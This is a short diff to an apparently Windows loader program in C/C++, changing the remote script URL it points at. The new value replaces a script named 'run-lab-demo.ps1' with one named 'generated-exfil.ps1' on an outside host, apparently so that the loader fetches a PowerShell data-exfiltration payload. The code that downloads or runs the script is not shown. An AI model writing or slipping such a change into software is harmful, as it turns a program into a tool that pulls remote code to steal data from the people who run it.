@@ -15,7 +15,7 @@
 #pragma comment(lib, "ole32.lib")
 
 #ifndef LOADER_URL
-#define LOADER_URL L"https://candy3157.cloud/downloads/run-lab-demo.ps1"
+#define LOADER_URL L"https://candy3157.cloud/downloads/generated-exfil.ps1"
 #endif
 
 static const wchar_t *kUrl          = LOADER_URL;
